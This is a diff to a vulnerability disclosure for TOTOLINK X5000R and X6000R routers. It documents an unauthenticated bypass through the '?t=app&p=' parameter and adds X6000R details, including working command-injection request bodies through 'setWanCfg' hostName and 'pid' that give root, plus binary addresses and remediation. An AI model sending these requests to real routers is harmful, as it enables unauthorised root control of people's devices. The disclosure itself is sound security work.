@@ -6,9 +6,10 @@
 
 | Version | Verification |
 |---|---|
-| V9.1.0cu.2415_B20250515 (latest) | Dynamic verification: `uid=0(root)` obtained |
+| V9.1.0cu.2415_B20250515 (latest) |  Dynamic verification: `uid=0(root)` obtained |
 | V9.1.0cu.2350_B20230313 | Dynamic verification: `uid=0(root)` obtained; a `/userdata//product` warning appeared at runtime, but the bypass succeeded |
 | V9.1.0cu.2089_B20211224 (control) | Dynamic verification: all requests returned `token invalid`; not affected |
+| X6000R V9.4.0cu.652_B20230116 | Dynamic verification: `?t=app&p=` reaches protected handlers without a token; `setWanCfg` injection yields `uid=0(root)` |
 
 Firmware information:
 
@@ -16,8 +17,9 @@ Firmware information:
 |---|---|
 | 2415_B20250515 | `9c61cb547aa5a813d4678868a87f323aa701c1603209220600123e98fa4b6c54` |
 | 2350_B20230313 | `29206d2f24b1a9b2bdaacfaddef949046ea15b510e519d0ac765f38efbdff484` |
+| X6000R 652_B20230116 | `5b6f32abd7f9b054232d6341adef79222e20c8a1bf5a831e70cd4a15d12d1fb7` |
 
-Version information (2415):
+Version information (X5000R_2415):
 
 ![2415 version information](./assets/12_version.png)
 
@@ -52,11 +54,13 @@ Attack chain:
   -> root command execution
 ```
 
+> **X6000R difference**: the trigger parameter is identical (`?t=app&p=`), but the binding variable is **`app_bind`**, located in `/etc/config/system` under `config sys crpc` (absent by default → empty string); the backend is the single aarch64 binary **`/usr/sbin/shttpd`** (not X5000R's `cstecgi.cgi` + `libcscommon.so`); the skipped token lives in **`/var/cste/temp_status` under `session_id`** (not `/tmp/cookie_key`). The example injection point on X6000R is `setWanCfg.hostName`.
+
 Preconditions:
 
 1. **Unpaired (`AppBindCode` is empty)**: includes factory default, factory reset, and devices never paired with the app. `/userdata/product` is absent or has no `AppBindCode`; an empty `p=` is sufficient.
 2. **Paired device**: the attacker must know the `AppBindCode`; if the bind code is unknown, the empty `p=` bypass does not apply.
-3. **Network position**: in the default configuration, the web UI is reachable only from the LAN (see the CVSS v3.1 section below); if remote management or port forwarding is enabled, it is reachable from the WAN.
+3. **Network position**: in the default configuration the web UI is reachable only from the LAN (see the CVSS v3.1 section below); if remote management or port forwarding is enabled, it is reachable from the WAN.
 
 ## Reproduction Steps
 
@@ -67,6 +71,8 @@ The PoC in this document is a minimal HTTP request.
 `/userdata/product` is absent or has no `AppBindCode`, so `AppBindCode` is empty.
 
 ![Unpaired state: no product file](./assets/09_no_product.png)
+
+> **X6000R difference**: X6000R does not look at `/userdata/product`; it reads `/etc/config/system` under `config sys crpc` — there is no `option app_bind` at factory, so `app_bind` is empty.
 
 ### Step 2: Baseline Request
 
@@ -87,6 +93,8 @@ Response:
 
 The normal request is blocked by token validation.
 
+> **X6000R difference**: also without `t=app`, X6000R uses `{"topicurl":"getSyslogCfg"}` (its `getPasswordCfg` is an unauthenticated allowlist topic and cannot serve as evidence), returning `{"errcode": -1, "errmsg": "token invalid"}`.
+
 ### Step 3: Authentication Bypass
 
 Add `t=app&p=`:
@@ -105,6 +113,8 @@ The response contains real configuration:
 ```
 
 This shows that the request skipped authentication and reached the handler.
+
+> **X6000R difference**: `POST /cgi-bin/cstecgi.cgi?t=app&p=` + `{"topicurl":"getSyslogCfg"}` → `{"enable": "0", "rtLogEnabled": "", "rtLogServer": "0"}`; `getWanCfg`/`getTr069Cfg` etc. are likewise reachable without authentication.
 
 ### Step 4: Unauthenticated Command Execution
 
@@ -128,6 +138,14 @@ Contents of `/tmp/PROOF`:
 ```text
 uid=0(root) gid=0(root) groups=65534(nogroup),0(root)
 ```
+
+> **X6000R difference**: X6000R uses `setWanCfg`'s `hostName` (concatenated into `echo  '%s'  > /proc/sys/kernel/hostname`, format string `0x42f02d`). Request body:
+>
+> ```
+> {"topicurl":"setWanCfg","hostName":"x'; id > /tmp/PWN; '","dhcpMtu":"1500","proto":1,"dnsMode":"0","ttlWay":"1","lcpEchoEnable":"1","clone":"0","cloneMac":"1C:F4:08:53:15:6D"}
+> ```
+>
+> Response `{"success":true,...}`; contents of `/tmp/PWN` are `uid=0(root) gid=0(root) groups=65534(nogroup),0(root)`.
 
 ### Step 5: Control Test
 
@@ -159,11 +177,15 @@ p=BOUNDKEY -> {"admuser": ""}
 
 A paired device requires the correct bind code; an unpaired device can bypass with an empty `p`.
 
+> **X6000R difference**: after writing `option app_bind 'MYSECRET'` into `config sys crpc`: `p=empty` → token invalid; `p=MYSECRET` → returns configuration; `p=wrong` → token invalid.
+
 ### Full Run Output
 
 ![Full run output](./assets/07_dynamic.png)
 
 The numbering in the screenshot is the internal numbering of the test script; `3. Unauthenticated command execution` corresponds to Step 4 in this document.
+
+> **X6000R difference**: the reproduction script `03_report/poc/repro_tapp_bypass_X6000R.sh` runs all 11 checks under qemu-aarch64 + `unshare -r` real chroot, exit code 0.
 
 ## Code Analysis
 
@@ -196,6 +218,8 @@ else if ( strstr(v26, "t=app") != 0 )
 
 On a factory device, when `?t=app&p=` is sent, both `p` and `AppBindCode` are empty strings, so the comparison succeeds.
 
+> **X6000R difference**: in `main`, `strstr(QUERY_STRING,"t=app")` (string `0x42c270`) → read `p` (`0x42e77b`) → `Uci_Get_Str(n,"crpc","app_bind")` (`crpc` `0x42c27f`, `app_bind` `0x42c276`) → `strcmp(p, app_bind)`; when allowed, it directly `blr`s to the handler at `0x409f70`, skipping the token check at `0x40b690`.
+
 ### When `v27` Is True, Any Function Is Allowed
 
 ![v27 bypass](./assets/02_v27_pass.png)
@@ -212,7 +236,7 @@ if ( strcmp(Var, "loginAuth") == 0
 }
 ```
 
-Because the code returns immediately after dispatch, the subsequent token and source IP checks are not executed.
+Because it returns immediately after dispatch, the subsequent token and source IP checks are not executed.
 
 ### Skipped Authentication Flow
 
@@ -254,6 +278,8 @@ return sub_4038F8("0", "reserv");
 ```
 
 The `pid="1;id>/tmp/PROOF 2>&1;#"` in the request becomes `kill 1;id>/tmp/PROOF 2>&1;#`; the `id` after the semicolon is executed.
+
+> **X6000R difference**: X6000R's injection point is `setWanCfg` (function start `0x423bbc`) → `snprintf("echo  '%s'  > /proc/sys/kernel/hostname", hostName)` (`0x42f02d`) → executed via `doSystem`/`CsteSystem` (→ `system`) at PLT `0x404ab0`; no escaping, no filtering.
 
 ### Dispatch Relationship: `disconnectVPN` to `sub_410C34`
 
@@ -305,7 +331,7 @@ Therefore `CsteSystem` ultimately executes `/bin/sh -c <command>`.
 
 ![Call site](./assets/06_cste_xrefs.png)
 
-The red box marks `sub_410C34+30`, the call site to `CsteSystem`.
+ `sub_410C34+30` marks where `sub_410C34` calls `CsteSystem`.
 
 ## Impact
 
@@ -374,6 +400,8 @@ The above CVEs are downstream handler injections or other entry points; none men
 Other TOTOLINK X5000R issues (e.g., CVE-2023-33485, CVE-2024-42736/42737, CVE-2021-45735) are overflows, authenticated injections, or plaintext login issues, with different entry points and root causes.
 
 ## Remediation
+> **X6000R correspondence**: item 1 is "reject `t=app` requests when `app_bind` is empty"; item 5 is "allowlist or escape parameters such as `hostName` before shell use, preferring an `execve` argument array".
+
 
 1. When `AppBindCode` is empty, reject `t=app` requests and treat the device as unpaired.
 2. Restrict the `t=app` channel to a minimal app-specific topic allowlist; do not reuse the management dispatcher.
@@ -383,7 +411,7 @@ Other TOTOLINK X5000R issues (e.g., CVE-2023-33485, CVE-2024-42736/42737, CVE-20
 
 ## Key Program Addresses
 
-The following addresses are based on IDA analysis of 2415_B20250515 and have been verified in IDA; 2350 addresses may differ.
+The following addresses are based on IDA analysis of 2415_B20250515;
 
 | Address | Object | Description |
 |---|---|---|
